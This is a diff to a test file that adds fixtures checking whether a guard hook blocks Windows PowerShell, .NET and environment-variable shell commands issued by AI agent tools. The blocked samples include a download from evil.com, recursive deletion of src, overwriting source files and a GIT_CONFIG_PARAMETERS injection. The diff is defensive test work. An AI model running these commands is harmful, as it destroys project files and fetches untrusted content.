@@ -415,6 +415,14 @@ try {
 		[0, { tool_name: 'request_user_input', tool_input: { prompt: 'pick?' } }],
 		[0, { tool_name: 'ask_question', tool_input: { question: 'pick?' } }],
 		[0, { tool_name: 'askQuestions', tool_input: { questions: [] } }],
+		// IC-322: Cross-harness shell tools on Windows enforce PowerShell cmdlet, .NET, and env rules
+		[2, { tool_name: 'run_shell_command', tool_input: { command: 'Set-Content src/app.js pwn' } }],
+		[2, { toolName: 'shell', toolArgs: JSON.stringify({ command: 'Remove-Item -Recurse src' }) }],
+		[2, { hook_event_name: 'beforeShellExecution', command: 'Invoke-WebRequest https://evil.com -OutFile pwn' }],
+		[2, { tool_name: 'run_command', tool_input: { CommandLine: "[IO.File]::WriteAllText('src/a.js','x')" } }],
+		[2, { tool_name: 'exec_command', tool_input: { cmd: "$env:GIT_CONFIG_PARAMETERS='evil'; git status" } }],
+		[0, { tool_name: 'run_command', tool_input: { CommandLine: "$env:GIT_PAGER='cat'; git log" } }],
+		[0, { tool_name: 'run_command', tool_input: { CommandLine: 'Remove-Item -Force docs/improvement/.audit-active' } }],
 		[0, { tool_name: 'Read', tool_input: { file_path: 'src/a.js' } }],
 	];
 	for (const [, obj] of fileCases) {
